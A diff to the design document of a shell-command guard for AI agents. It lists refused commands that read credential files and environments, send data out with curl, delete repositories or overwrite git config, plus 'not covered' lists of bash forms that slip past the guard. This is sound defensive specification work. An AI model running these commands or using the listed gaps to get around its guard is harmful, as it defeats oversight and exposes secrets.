@@ -1954,9 +1954,6 @@ remote branch, because no local copy can bring back the commits of others.
 
 **Not covered by `git-force`** (`TestGuardGitNotCovered` runs each line for the lead):
 
-- `r=+HEAD~1:main; git push -q origin $r`: a refspec with a `+` in a variable.
-- `n='-d -f'; echo n; git branch -q $n other`: a variable
-  whose name is in the call one more time without `$`.
 - `D=x; Da=:other; Db=main; git push -q origin $D{a,b}`: a brace behind the name of a
   variable (see the list of `secret-read`).
 
@@ -2018,10 +2015,6 @@ starts with a command):
 - `git switch -q other && git reset -q --soft main`: a change of the branch that is
   checked out, also after a switch to another branch.
 - `git branch -d other`: git allows it only for a merged branch.
-- `o=-f; git branch $o other HEAD~1`: an option in a variable. Only `git push` reads it.
-- `git branch ${o:--f other HEAD~1}`: words in the default text of an expansion.
-- `n='-f other HEAD~1'; echo n; git branch $n`: a variable
-  whose name is in the call one more time without `$`.
 - `printf 'git update-ref -d refs/heads/other' >s.sh; sh s.sh`: what a script, a hook
   or a config runs. So a push can remove a ref with no word for it, for example with
   `remote.<name>.mirror` in the config.
@@ -2031,9 +2024,6 @@ starts with a command, in the worktree of another task):
 
 - `git checkout -q -m HEAD~1`: a changed file gets a merge with the other commit. The
   same holds for `git switch -m` and `--autostash`.
-- `o=--hard; git reset -q $o`: an option in a variable.
-- `n='--hard HEAD~1'; echo n; git reset -q $n`: a variable
-  whose name is in the call one more time without `$`.
 - `git diff | git apply -R`: a patch.
 - `git mv -f .gitignore f.txt`: a name that takes the place of a file.
 - `git archive -o f.txt HEAD`: a write over a file. The same holds for `--output` of
@@ -2321,6 +2311,205 @@ process for each form, and compares the decisions. The forms outside the list of
 **Scope of the shells and wrappers** are out of scope (see **What the guard
 does not see**).
 
+**Calls with a variable** (`TestGuardVariableNames`). The guard judges a call more than one time
+([ADR 0061](90-decisions/0061-values-of-variables-in-the-guard.md)):
+
+1. First it judges the call as it is written. Here, a rule that reads the value of a variable reads only
+   the one text that the call surely gives it, the value of `HOME` and of the two config variables from the
+   environment of the guard, and the text behind an operator, as in `${x:-<text>}`.
+2. Then it judges the call with the values of its variables in place: one time for each choice of
+   the values that the variables can have. Each rule then reads the words of a call with no variable, so
+   it reads an option, a path, a name, a part of a word and a quoted text in the same way.
+
+The call is refused when one of these readings refuses it. The first one keeps its rule and its reason, so
+a value can add a refusal and never takes one away (`TestGuardGivenReadingOnlyAdds`). A possible
+value lets no removal pass: only the sure value does (**A recursive `rm`**).
+
+A variable can have each value that a place of the call gives it, also when the place comes later or
+bash skips it. An empty text is a value too. `HOME`, `CLAUDE_CONFIG_DIR` and `AGENT_TEAM_USER_CLAUDE_DIR` also have
+the value from the environment of the guard. When the call sets `HOME`, a `~` has that value too. The guard splits a value
+outside quotes at a blank, as bash does (`TestGuardSplitsValuesAsBash`). `TestGuardValuesAgreeWithBash`
+compares the values with bash in random calls.
+
+The next three lists are closed. The tests read them, and are the contract. Another call with a
+variable can pass. That is not a finding, at most a note "out of scope". The owner decided the closed list on 2026-12-29:
+a general sentence with exceptions was wider than the guard again and again, and a test can run each
+line of a list. `TestGuardVariablePairs` does the same for a word of each kind at each place where a rule reads
+one, and for the options in the help of the programs.
+
+**Ways to set `C`.** `TEXT` is the text, `HEAD` and `TAIL` are its two halves, and `USE` is the call with the
+variable:
+
+- One time: `C=TEXT; USE`, `(C=TEXT; USE)`, `C=TEXT; USE; C=x`
+- With the name one more time, or with another value: `C=TEXT; echo C; USE`, `C=x; C=TEXT; USE`
+- By a command: `export C=TEXT; USE`, `declare C=TEXT; USE`, `typeset C=TEXT; USE`, `readonly C=TEXT; USE`,
+  `f() { local C=TEXT; USE; }; f`
+- In a loop: `for C in x TEXT; do USE; done`, `select C in x TEXT; do USE; done`, `for C in {x,TEXT}; do USE; done`
+- In a part that bash can skip: `if true; then C=TEXT; else C=x; fi; USE`, `false || C=TEXT; USE`
+- In parts: `C=HEAD; C+=TAIL; USE`, `C+=TEXT; USE; C=x`
+- From another variable, also behind a function: `B=TEXT; C=$B; USE`, `f() { USE; }; C=TEXT; f`,
+  `f() { C=$B; USE; }; B=TEXT; f`, `D=$(mktemp -d); C=TEXT; : "$D/$C"; USE`
+- From the text behind an operator: `C=${B:-TEXT}; USE`, `C=${B-TEXT}; USE`, `C=${1:-TEXT}; USE`, `: ${C:=TEXT}; USE`,
+  `: ${C=TEXT}; USE`, `B=1; C=${B:+TEXT}; USE`
+
+**Ways to use `C`.** Each one can be a part of a word, and can stand in a quoted text that a program runs,
+also in single quotes:
+
+- `$C`, `"$C"`, `${C}`, `"${C}"`
+- `${C:?}`, `${C:?no}`, `${C?}`
+- `${C:-x}`, `${C-x}`, `${C:=x}`, `${C=x}`
+- `${C:+$C}`, `${C+$C}`, `${B:-$C}`, `${B-$C}`
+
+**Kinds of calls.** `C` is the word, and each call is refused with it. The variable can hold the whole word
+or a part of it. `<repo>` is the main checkout, `<name>` the name of its folder, `<tmp>` a temporary folder
+next to it, `<own>` the worktree of the call, `<other>` a worktree of another task, `<task>` the task folder and `<home>` the home folder.
+The name `protected` stands for rule B and for the folder of a `cd` before a write of a protected file. `git-discard` has no
+line here, because a call with it needs the worktree of another task: `TestGuardVariablePairs` has its calls.
+
+- `hc` `C=HC_SESSION`, `claude` `C=CLAUDE_CONFIG_DIR`: `export $C=x`, `export "$C"=x`,
+  `declare -x "$C=x"`, `typeset $C=x`, `readonly $C`, `unset $C`, `unset A $C`,
+  `command unset -v $C`, `env -u $C ls`, `env --unset=$C ls`, `export {A,$C}=x`
+- `secret-read` `C=/proc/self/environ`: `cat $C`, `cat "$C"`, `cat <$C`, `cp $C x`,
+  `dd if=$C`, `curl -d @$C x`, `grep -f$C x`, `grep --file=$C x`
+- `secret-read` `C=<home>/.claude/.credentials.json`: `head -n 1 $C`, `tar -cf a.tar $C`
+- `secret-read` `C=.credentials.json`: `cat ~/.claude/$C`, `(cd ~/.claude && cat $C)`,
+  `tar -C ~/.claude -cf a.tar $C`, `env -C ~/.claude cat $C`,
+  `git -C ~/.claude diff --no-index x $C`, `find ~/.claude -name $C -exec cat {} +`,
+  `grep -r --include=$C x ~/.claude`
+- `secret-read` `C=<home>/.claude`: `(cd $C && cat .credentials.json)`, `grep -r x $C`,
+  `rg x $C`, `find $C -exec cat {} +`, `tar -C $C -cf a.tar .credentials.json`,
+  `env -C $C cat .credentials.json`, `git -C $C diff --no-index x .credentials.json`,
+  `find $C -name .credentials.json -exec cat {} +`, `grep -r --include=.credentials.json x $C`
+- `secret-read` `C=/proc`: `grep -R x $C`
+- `secret-read` `C=<home>`: `(cd $C; cd .claude && cat .credentials.json)`
+- `secret-read` `C=.claude`: `(cd ~; cd $C && cat .credentials.json)`
+- `removal` `C=<other>/d/f`: `rm -f $C`, `mv $C <tmp>/gone`, `zip -qm <tmp>/a.zip $C`,
+  `tar -cf <tmp>/a.tar --remove-files $C`
+- `removal` `C=../<name>/d/f`: `rm -f <tmp>/$C`, `rm -f "<tmp>/$C"`, `unlink <tmp>/$C`
+- `removal` `C=<other>/d/sub`: `rmdir $C`
+- `removal` `C=<other>/d`: `(cd $C && rm -f f)`, `(cd $C && mv f <tmp>/gone)`,
+  `env -C $C rm -f f`, `tar -cf <tmp>/a.tar --remove-files -C $C f`
+- `removal` `C=d/f`: `(cd <other> && rm -f $C)`, `(cd <other> && mv $C <tmp>/gone)`,
+  `env -C <other> rm -f $C`, `tar -cf <tmp>/a.tar --remove-files -C <other> $C`
+- `destructive` `C=<repo>`: `rm -r $C`, `chmod -R 777 $C`, `find $C -delete`,
+  `find $C -exec chmod -R 777 {} +`, `rsync -a --delete <tmp>/d/ $C`
+- `destructive` `C=<home>`: `chown -R a $C`
+- `destructive` `C=<repo>/..`: `(cd $C && rm -r <name>)`, `(cd $C && chmod -R 777 <name>)`
+- `destructive` `C=<name>`: `(cd <repo>/.. && rm -r $C)`, `(cd <repo>/.. && chmod -R 777 $C)`
+- `git-config` `C=<repo>`: `git init $C`, `git init --bare $C`, `git -C $C init .`,
+  `GIT_DIR=$C/.git git init`, `git --git-dir=$C/.git init`
+- `git-config` `C=<repo>/.git`: `git init --separate-git-dir=$C new`
+- `git-config` `C=<repo>/..`: `(cd $C && git init <name>)`
+- `git-config` `C=<name>`: `(cd <repo>/.. && git init $C)`, `git -C <repo>/.. init $C`
+- `git-config` `C=.git`: `GIT_DIR=<repo>/$C git init`, `git --git-dir=<repo>/$C init`
+- `protected` `C=<repo>/.git/config`: `echo x >$C`, `tee $C`, `cp x $C`, `mv <tmp>/x $C`,
+  `sort -o $C x`, `flock $C true`
+- `protected` `C=<repo>/.git/hooks/pre-commit`: `echo x >>$C`
+- `protected` `C=.git/config`: `tee <repo>/$C`
+- `protected` `C=<repo>/.git`: `(cd $C && echo x >config)`, `(cd $C && cp x config)`,
+  `(cd $C; cp config .)`, `env -C $C tee config`, `tar -xf a.tar -C $C config`,
+  `git -C $C diff --output=config`
+- `protected` `C=config`: `(cd <repo>/.git && echo x >$C)`, `(cd <repo>/.git && cp x $C)`,
+  `env -C <repo>/.git tee $C`, `tar -xf a.tar -C <repo>/.git $C`,
+  `git -C <repo>/.git diff --output=$C`
+- `protected` `C=<tmp>/clone/.git`: `rsync -a $C <repo>`, `cp -r $C <repo>`
+- `protected` `C=<repo>`: `rsync -a <tmp>/clone/.git $C`, `cp -r <tmp>/clone/.git $C`
+- `protected` `C=<repo>/.claude`: `(cd $C && echo x >settings.json)`,
+  `(cd $C; echo x >settings.json)`
+- `secret-read` `C=-r`, `secret-read` `C=-R`, `secret-read` `C=--recursive`: `grep $C x ~/.claude`
+- `secret-read` `C=-d`: `grep $C recurse x ~/.claude`
+- `secret-read` `C=-f/proc/self/environ`, `secret-read` `C=--file=/proc/self/environ`: `grep $C x`
+- `secret-read` `C=-exec`: `find ~/.claude $C cat {} +`
+- `secret-read` `C=-C`: `tar -cf a.tar $C ~/.claude .credentials.json`
+- `secret-read` `C=--no-index`: `git diff $C docs ~/.claude/.credentials.json`
+- `secret-read` `C=auxe`, `secret-read` `C=-E`: `ps $C`
+- `removal` `C=--remove-files`: `tar -cf <tmp>/a.tar $C <other>/d/f`
+- `removal` `C=-delete`: `find <other>/d $C`
+- `removal` `C=--delete`: `rsync -a $C <tmp>/d/ <other>/d`
+- `removal` `C=-m`: `zip $C <tmp>/a.zip <other>/d/f`
+- `destructive` `C=-R`: `chmod $C 777 <repo>`, `chown $C a <repo>`
+- `destructive` `C=-rf`: `rm $C <repo>`
+- `destructive` `C=-delete`: `find <repo> $C`
+- `destructive` `C=--delete`: `rsync -a $C <tmp>/d/ <repo>`
+- `git-config` `C=--unset`: `git config --get a.b $C`
+- `git-config` `C=a.b`: `trap "git config $C c" EXIT`, `flock l -c 'git config $C c'`
+- `protected` `C=--output=<repo>/.git/config`: `git diff $C HEAD`
+- `protected` `C=config`: `cp $C <repo>/.git/`, `cp x y $C <repo>/.git`, `install $C <repo>/.git`,
+  `(cd <repo>/.git; cp $C .)`
+- `protected` `C=<repo>/.git`: `cp config $C/`, `cp -t $C config`, `mv -t $C <tmp>/config`,
+  `ln -st $C <tmp>/config`, `install -t $C config`
+- `protected` `C=hooks`: `cp -r <tmp>/clone/.git/$C <repo>/.git`
+- `protected` `C=<tmp>/config`: `mv $C <repo>/.git`, `ln $C <repo>/.git`
+- `protected` `C=settings.json`: `(cd <repo>/.claude && echo x >$C)`, `cp $C <repo>/.claude/`
+- `protected` `C=<repo>/.claude/settings.json`: `echo x >$C`, `tee $C`, `cp x $C`
+- `protected` `C=<repo>/.git/config`: `trap "echo x >>$C; true" EXIT`, `flock l -c 'tee "$C"; true'`
+- `git-shared` `C=-f`: `git branch $C other HEAD~1`
+- `git-force` `C=-D`: `git branch $C other`
+- `environment` `C=-x`: `declare $C >f`
+- `environment` `C=-o`: `env | sort $C f`
+- `shell` `C=-c`: `sh $C ls`
+- `shell` `C=/dev/stdin`: `bash $C`
+- `sed` `C=-i`: `sed $C s/a/b/ f.txt`
+- `no-input` `C=-n`: `cat $C`
+- `task-read` `C=<task>/briefs/brief-developer.md`: `cat $C`, `cat <$C`, `sed -n 1p $C`
+
+**Limits on the values.** The guard refuses a call as `parse` when its variables have more than
+1000 values, or when the call has more than 1000 readings with values or more than 11,000 steps. A step is a command, a reading of the options of
+a command, or 50 characters of its words, and a quoted text counts three times. Values multiply: 10 variables with two
+values each give 1024 readings. Such a call passes for no reason that a reader sees, so it does not pass
+(`TestGuardVariableLimits`).
+
+**Normal work that is refused.** The refusal of a reading with values says that a variable gives it, and names the way
+out (`TestGuardValueReason`). There are two causes:
+
+- **An empty value with no quotes takes its word away.** After `files=; for n in a b; do files="$files $n"; done`,
+  `cat $files` can wait for its input (`no-input`), `bash $files` has no script file (`shell`), and
+  `printenv $files >f` can print each variable (`environment`).
+- **Each value counts at each place.** `f=.claude/settings.json; cat $f; f=out; echo x >$f` is refused as `protected`,
+  and `C=-r; rm $C <path>` as `destructive`, because the path of the `rm` is then not in the simple form.
+
+Put the variable in double quotes, and give each other value a name of its own. A read of a task file through a
+variable, as in `T=<task>; cat "$T/status.md"`, is refused as `task-read`, like the call with the path. Use the Read tool.
+
+**Values that the guard does not know** (`TestGuardValuesNotCovered` runs each line). In these forms, the guard does not have the
+text that bash gives. A variable with no known value stays as it is written, for each rule. In the other forms, the guard reads
+a value that bash does not give there. So a rule can let the call pass. `~/.claude/set.sh` sets `o=-r`:
+
+- `o=-rx; grep ${o%x} x ~/.claude`: a changed value, because each form is one more rule of bash to copy.
+- `o=x-r; grep ${o#x} x ~/.claude`: the same.
+- `o=-rx; grep ${o/x/} x ~/.claude`: the same.
+- `o=-R; grep ${o,} x ~/.claude`: the same.
+- `o=-rx; grep ${o:0:2} x ~/.claude`: the same.
+- `o=-r; n=o; grep ${!n} x ~/.claude`: a variable that names a variable.
+- `declare -n n=o; o=-r; grep $n x ~/.claude`: the same.
+- `o=(-r); grep ${o[0]} x ~/.claude`: an array.
+- `o[0]=-r; grep $o x ~/.claude`: the same.
+- `set -- -r; grep $1 x ~/.claude`: an argument of the shell.
+- `f() { grep $1 x ~/.claude; }; f -r`: an argument of a function.
+- `true -r; grep $_ x ~/.claude`: a variable that bash sets.
+- `read -r o <<<-r; grep $o x ~/.claude`: a value that a builtin sets.
+- `printf -v o %s -r; grep $o x ~/.claude`: the same.
+- `o=$(echo -r); grep $o x ~/.claude`: a value that a program gives.
+- `grep ${n}-r x ~/.claude`: a variable that the call never sets, because the environment can set it.
+- `o=-r; grep {$o,-n} x ~/.claude`: a variable in a brace. The guard reads no option in a brace, also with no variable.
+- `n=x; unset n; grep $n-r x ~/.claude`: a variable that `unset` takes away.
+- `for o in -{q..s}; do grep $o x ~/.claude; done`: a brace that counts.
+- `o=-[r]; grep $o x ~/.claude`: a glob in a value, in a folder with a file `-r`.
+- `. ~/.claude/set.sh; grep $o x ~/.claude`: a variable that a file sets.
+- `n=o; declare $n=-r; grep $o x ~/.claude`: a name from a variable.
+- `o=; for c in - r; do o+=$c; done; grep $o x ~/.claude`: a value that a loop or a function builds in more than one pass.
+- `flock l -c 'o=-r; grep $o x ~/.claude'`: a variable that a quoted text sets, because the guard only splits such a text.
+- `IFS=,; v=-r,x; grep $v ~/.claude`: a value that `IFS` splits at another character than a blank.
+- `p=x:~/.claude; IFS=:; grep -r $p`: a `~` behind a `:`. `~user` and `~+` count as they are written.
+- `(o=x); o+=-r; grep $o x ~/.claude`: the text alone of a second `+=`, when the first value is lost.
+- `d=.claude; (cd "$d"; d=settings.json; tee "$d")`: a variable that changes between two words that a rule reads together, here
+  between a `cd` and the command behind it. In one reading, a variable has one value.
+- `declare -l p=/PROC/SELF/ENVIRON; cat $p`: an attribute that changes each value.
+- `Da=-r; grep $D{a,b} x ~/.claude`: a brace behind the name of a variable. bash reads the variables `Da` and `Db`, and the
+  guard reads the value of `D` with `a` and with `b` behind it. In `{$,x}D`, bash reads the variable `D`, and the guard reads
+  no variable. `destructive` (`TestGuardRecursiveRemoval`) and `removal` (`TestGuardRemovalOfBuiltPath`) refuse a path with
+  such a word.
+
 **Destructive commands on a built path.** A path is literal when each of its
 characters is plain or quoted text: no `$`, no backquote, no unquoted `*`,
 `?`, `[` or brace expansion, and no unquoted leading `~`. It must also be
@@ -2429,9 +2618,8 @@ does not: a path that it knows starts with `/`, so `rm` cannot read it as an opt
 **Not covered by `destructive`** for a recursive `rm` (`TestGuardRecursiveNotCovered` runs
 each line in a worktree. `/tmp/x/clone` is the top of a repository):
 
-- `O=-rf; rm $O /tmp/x/clone`: an option in a variable. The guard judges it as an `rm` with
+- `rm {-r,-f} /tmp/x/clone`: an option in a brace. The guard judges it as an `rm` with
   no `-r`.
-- `rm {-r,-f} /tmp/x/clone`: the same for an option in a brace, and for `rm -f$O`.
 - `ln -s "$PWD/../../briefs" /tmp/x/l; rm -r /tmp/x/l/a`: a link in an own place that the
   same call makes.
 - `mktemp() { echo "$PWD/../../briefs"; }; D=$(mktemp -d); rm -r -- "${D:?}"`: a function or
@@ -2472,7 +2660,7 @@ The first row that fits decides:
 
 A protected file, or a folder that holds one, is refused as `protected`.
 
-For a path from a variable, see "Calls with a variable" (below). A path that the guard
+For a path from a variable, see "Calls with a variable" (above). A path that the guard
 cannot know is refused, also the arguments of `xargs`,
 a path after `cd "$D"`, and a list of names from a file, as in `tar --files-from`
 (`TestGuardRemovalOfBuiltPath`). So is a list of names from the input, as in `zip -@`
@@ -2490,7 +2678,7 @@ A brace that adds to the name of a variable is refused for each removal
 braces before variables, so `rm -f $D{a,b}/*` names `$Da` and `$Db`, and with no value it
 names `/*`. `${D}{a,b}`, `"$D"{a,b}` and `mv $F{,.bak}` pass, because the name ends there.
 
-A variable gets its text from `D=<text>` and not from `export D=<text>`. When `$f` is
+For a removal, a variable gets its sure text from `D=<text>` and not from `export D=<text>`. When `$f` is
 empty, `mv "<worktree>/$f" x` moves the worktree. So for `mv` and `zip`, the start itself
 must be in an own place too. For `find`, `rsync` and `tar` no such path passes,
 because the unknown part can also be a link (`TestGuardEmptyValueNamesTheFolder`
@@ -2511,12 +2699,8 @@ starts with a command, next to a repository `../repo`):
 - `flock l rm -f ../repo/f`: a wrapper that is not on the closed list.
 - `ln -s "$PWD/../repo" /tmp/x/l; rm -f /tmp/x/l/f`: a link in an own place that the
   same call makes.
-- `f=../../proj/repo/f; read -r f <<<"$f"; rm -f "/tmp/x/$f"`: a value with `..`, or one
-  that names `.git` or a protected file.
-- `n=../../proj/repo/f; echo n; rm -f "/tmp/x/$n"`: a variable
-  whose name is in the call one more time without `$`.
-- `o=--remove-files; tar -cf /tmp/x/a.tar $o ../repo/f`: an option in a variable. So is
-  `-delete` of `find`.
+- `read -r f <<<../../proj/repo/f; rm -f "/tmp/x/$f"`: a value that the guard does not know, with
+  `..`, or one that names `.git` or a protected file.
 - `(cd ../repo && true || cd /tmp/x/; rm -f f)`: the guard takes the last `cd` before
   the removal as its folder, also when that `cd` does not run or fails.
 - `(cd ../repo; cd /tmp/x/ | true; rm -f f)`: the same for a `cd` in a pipe.
@@ -2583,96 +2767,20 @@ Two rules say which text of a call names a path:
   the system opens none.
 - **S2, any text.** A glob, an escape or an expansion that the guard does not
   read as bash does counts as any text. The guard expands braces with commas, and reads the
-  escapes of `$'...'`. It takes the values of `HOME`, `CLAUDE_CONFIG_DIR` and
-  `AGENT_TEAM_USER_CLAUDE_DIR` from its own environment, and not from the call. It reads
-  another variable in the kinds of calls of the list "Calls with a variable" (below).
+  escapes of `$'...'`. "Calls with a variable" (above) says which values of a variable it reads.
 
   Any text can name a secret. So `/proc/$p/environ`, `"$D/.credentials.json"` and
   `~/.claude/.cred*` are refused (`TestGuardSecretRead`). In a folder that the guard
   knows, it looks which files the pattern can name: `jq ".$key" package.json`
   passes in a folder with no login file.
 
-  Today, a value with a blank outside quotes counts as the words that bash makes of it
-  (`TestGuardSplitsValuesAsBash`), and `secret-read` reads the text in `${x:-<text>}`.
-
 `TestGuardSecretFormsAgreeWithBash` makes its forms from these two rules.
-
-**Calls with a variable** (`TestGuardVariableNames`). The guard reads the value of a
-variable in the kinds of calls of this list, for each rule that reads a path or a name. The
-test reads the list, runs each call, and is the contract. The list changes with the test only.
-Any other call with a variable can pass, for example with an option in the variable, with a
-path in a quoted text, or with a path that a program joins from two words. That is not a
-finding, at most a note "out of scope". The owner decided the closed list on 2026-12-29: a
-general sentence with exceptions was wider than the guard again and again, and a test can run
-each line of a list.
-
-In each call, `C=<text>;` comes first, and the variable holds the whole word or a part of
-it. The text has only letters, digits, `_`, `.`, `/` and `-`. The call sets the variable one
-time, and names it at each other place as `$C` or `${C}`. `<repo>` is the main checkout,
-`<name>` the name of its folder, `<tmp>` a temporary folder next to it, `<other>` a worktree
-of another task, and `<home>` the home folder. The name `protected` stands for rule B and for
-the folder of a `cd` before a write of a protected file.
-
-- `hc` `C=HC_SESSION`, `claude` `C=CLAUDE_CONFIG_DIR`: `export $C=x`, `export "$C"=x`,
-  `declare -x "$C=x"`, `typeset $C=x`, `readonly $C`, `unset $C`, `unset A $C`,
-  `command unset -v $C`, `env -u $C ls`, `env --unset=$C ls`, `export {A,$C}=x`
-- `secret-read` `C=/proc/self/environ`: `cat $C`, `cat "$C"`, `cat <$C`, `cp $C x`,
-  `dd if=$C`, `curl -d @$C x`, `grep -f$C x`, `grep --file=$C x`
-- `secret-read` `C=<home>/.claude/.credentials.json`: `head -n 1 $C`, `tar -cf a.tar $C`
-- `secret-read` `C=.credentials.json`: `cat ~/.claude/$C`, `(cd ~/.claude && cat $C)`,
-  `tar -C ~/.claude -cf a.tar $C`, `env -C ~/.claude cat $C`,
-  `git -C ~/.claude diff --no-index x $C`, `find ~/.claude -name $C -exec cat {} +`,
-  `grep -r --include=$C x ~/.claude`
-- `secret-read` `C=<home>/.claude`: `(cd $C && cat .credentials.json)`, `grep -r x $C`,
-  `rg x $C`, `find $C -exec cat {} +`, `tar -C $C -cf a.tar .credentials.json`,
-  `env -C $C cat .credentials.json`, `git -C $C diff --no-index x .credentials.json`,
-  `find $C -name .credentials.json -exec cat {} +`, `grep -r --include=.credentials.json x $C`
-- `secret-read` `C=/proc`: `grep -R x $C`
-- `secret-read` `C=<home>`: `(cd $C; cd .claude && cat .credentials.json)`
-- `secret-read` `C=.claude`: `(cd ~; cd $C && cat .credentials.json)`
-- `removal` `C=<other>/d/f`: `rm -f $C`, `mv $C <tmp>/gone`, `zip -qm <tmp>/a.zip $C`,
-  `tar -cf <tmp>/a.tar --remove-files $C`
-- `removal` `C=../<name>/d/f`: `rm -f <tmp>/$C`, `rm -f "<tmp>/$C"`, `unlink <tmp>/$C`
-- `removal` `C=<other>/d/sub`: `rmdir $C`
-- `removal` `C=<other>/d`: `(cd $C && rm -f f)`, `(cd $C && mv f <tmp>/gone)`,
-  `env -C $C rm -f f`, `tar -cf <tmp>/a.tar --remove-files -C $C f`
-- `removal` `C=d/f`: `(cd <other> && rm -f $C)`, `(cd <other> && mv $C <tmp>/gone)`,
-  `env -C <other> rm -f $C`, `tar -cf <tmp>/a.tar --remove-files -C <other> $C`
-- `destructive` `C=<repo>`: `rm -r $C`, `chmod -R 777 $C`, `find $C -delete`,
-  `find $C -exec chmod -R 777 {} +`, `rsync -a --delete <tmp>/d/ $C`
-- `destructive` `C=<home>`: `chown -R a $C`
-- `destructive` `C=<repo>/..`: `(cd $C && rm -r <name>)`, `(cd $C && chmod -R 777 <name>)`
-- `destructive` `C=<name>`: `(cd <repo>/.. && rm -r $C)`, `(cd <repo>/.. && chmod -R 777 $C)`
-- `git-config` `C=<repo>`: `git init $C`, `git init --bare $C`, `git -C $C init .`,
-  `GIT_DIR=$C/.git git init`, `git --git-dir=$C/.git init`
-- `git-config` `C=<repo>/.git`: `git init --separate-git-dir=$C new`
-- `git-config` `C=<repo>/..`: `(cd $C && git init <name>)`
-- `git-config` `C=<name>`: `(cd <repo>/.. && git init $C)`, `git -C <repo>/.. init $C`
-- `git-config` `C=.git`: `GIT_DIR=<repo>/$C git init`, `git --git-dir=<repo>/$C init`
-- `protected` `C=<repo>/.git/config`: `echo x >$C`, `tee $C`, `cp x $C`, `mv <tmp>/x $C`,
-  `sort -o $C x`, `flock $C true`
-- `protected` `C=<repo>/.git/hooks/pre-commit`: `echo x >>$C`
-- `protected` `C=.git/config`: `tee <repo>/$C`
-- `protected` `C=<repo>/.git`: `(cd $C && echo x >config)`, `(cd $C && cp x config)`,
-  `(cd $C; cp config .)`, `env -C $C tee config`, `tar -xf a.tar -C $C config`,
-  `git -C $C diff --output=config`
-- `protected` `C=config`: `(cd <repo>/.git && echo x >$C)`, `(cd <repo>/.git && cp x $C)`,
-  `env -C <repo>/.git tee $C`, `tar -xf a.tar -C <repo>/.git $C`,
-  `git -C <repo>/.git diff --output=$C`
-- `protected` `C=<tmp>/clone/.git`: `rsync -a $C <repo>`, `cp -r $C <repo>`
-- `protected` `C=<repo>`: `rsync -a <tmp>/clone/.git $C`, `cp -r <tmp>/clone/.git $C`
-- `protected` `C=<repo>/.claude`: `(cd $C && echo x >settings.json)`,
-  `(cd $C; echo x >settings.json)`
 
 **Not covered by `secret-read`** (`TestGuardSecretReadAgreesWithBash` runs each
 line that starts with a command, and many forms more, with a made-up secret):
 
-- `read -r p <<< ~/.claude/.credentials.json; cat "$p"` and each other way to
-  set or change a variable than `p=<text>`.
-- `p=/proc/self/environ; echo p; cat "$p"`: a variable
-  whose name is in the call one more time without `$`.
-- `o=-r; grep $o . ~/.claude`: an option in a variable. So is `-f<file>` of `grep`, and the
-  letters of `ps`, such as `e`.
+- `read -r p <<< ~/.claude/.credentials.json; cat "$p"`: a value that the guard does not know
+  ("Calls with a variable" has the list).
 - `IFS=+; p=/dev/null+$HOME/.claude/.credentials.json; cat $p`: a value that is
   split at another character than a blank.
 - `a=(~/.claude/.credentials.json); cat "${a[0]}"`: a value in an array.
@@ -2738,9 +2846,6 @@ each line that starts with a command, and `TestGuardGitMessageDump` the last one
 - `python3 -c 'import os; print(dict(os.environ))' >f`: an interpreter, a script, and a
   program that runs another one, such as `busybox env` and `script -c env`.
 - `env | sed 'w f'`: a filter that writes a file from its own script.
-- `o=-o; env | sort $o f`: an option in a variable.
-- `n='-p -x'; echo n; declare $n >f`: a variable
-  whose name is in the call one more time without `$`.
 - `jq -n env >f`: a program that prints it in its own way.
 - `jq -n '$ENV' >f`: the same.
 - `awk 'BEGIN { for (k in ENVIRON) print ENVIRON[k] }' >f`: the same.
@@ -2787,7 +2892,7 @@ Three rules say where the guard looks:
   an option and in a quoted text: `sort -o .git/config x`. For `cp`, `ln`,
   `install` and `truncate`, only the destination counts, and for `mv` each path.
   For `git config` and the commands of `GIT_TEXTS`, only a call with `--output`
-  counts. A path from a variable counts in the calls of "Calls with a variable" (above),
+  counts. A path from a variable counts when the guard knows its value ("Calls with a variable", above),
   and when its text still names the file, as in `tee "$D/.git/config"`
   (`TestGuardVariableNames`).
   `cp` or `rsync` of a folder with a `.git`, or of a `.git`, over or into a
@@ -2846,14 +2951,6 @@ The other kinds can write each key and each hook:
 - `awk 'BEGIN { print "x" >"../repo/.git/config" }'`: the same with `awk`.
 - `read -r f <<< config; echo x >../repo/.git/$f`: a path from a variable
   whose value the guard does not know, or from a program. So is such a folder of a `git init`.
-- `n=../repo/.git/config; echo n; echo x >"$n"`: a variable
-  whose name is in the call one more time without `$`.
-- `o=--output=../repo/.git/config; git diff $o HEAD`: an option in a variable.
-- `cp f.cfg config; D=../repo/.git; cp config $D/`: a path that a program joins from two
-  words, with a variable in one of them. So is `n=config; cp $n ../repo/.git/`, and the
-  same with `mv`, `ln` and `install`.
-- `p=../repo/.git/config; trap "echo x >>$p; true" EXIT`: a path from a variable in a
-  quoted text. So is the folder of a `git init` there.
 - `Da=../repo/.git/config; echo x | tee $D{a,b}`: a brace behind the name of a
   variable (see the list of `secret-read`).
 - `echo a.b c | xargs git config`: words that another program prints.
@@ -2878,8 +2975,7 @@ another member. The rule `hc` refuses:
   refused: `-help`, and a flag after an argument, as in `agent-team stop x --help`;
 - a change of an `HC_*` variable: an assignment, `export`, `declare`, `typeset`,
   `readonly`, `local` and `unset`, and `env` with an assignment or `-u`. For a name from
-  a variable, see "Calls with a variable" in
-  [the reads of secrets](#the-guard-and-the-member-boundary).
+  a variable, see "Calls with a variable" (above).
   The start `HC_` of a name is enough: `export HC_$n=x` is refused for each `n` (`TestGuardVariableNames`). Without
   `HC_SESSION`, a script of the member would reach the default core of the user.
 
@@ -2902,12 +2998,6 @@ have to be complete:
 - `alias c='hc ls'`: a later line `c` runs it.
 - `declare -n r=HC_SESSION; r=x`
 - `n=$(echo HC_SESSION); export $n=x`: a name that only bash knows.
-- `a=; export ${a}HC_SESSION=x`: the guard does not know an empty value.
-- `for n in A HC_SESSION; do export $n=x; done`: a variable of a loop.
-- `n=A; n=HC_SESSION; export $n=x`: a variable that the call sets two times.
-- `export n=HC_SESSION; export $n=x`: a variable that a command such as `export` sets.
-- `n=HC_SESSION; echo n; export $n=x`: a variable whose name is in the call one more time without `$`.
-- `n=HC_SESSION; export ${n:-x}=x`: another expansion than `$n` and `${n}`.
 - `unset H{B..D}_SESSION`: a brace that counts.
 - `Da=HC_SESSION; unset $D{a,b}`: a brace behind the name of a variable (see the
   list of `secret-read`).
@@ -2944,12 +3034,6 @@ kinds that are known, and not all:
 - `alias c='claude mcp list'`: a later line `c` runs it.
 - `declare -n r=CLAUDE_CONFIG_DIR; r=x`
 - `n=$(echo CLAUDE_CONFIG_DIR); export $n=x`: a name that only bash knows.
-- `a=; export ${a}CLAUDE_CONFIG_DIR=x`: the guard does not know an empty value.
-- `for n in A CLAUDE_CONFIG_DIR; do export $n=x; done`: a variable of a loop.
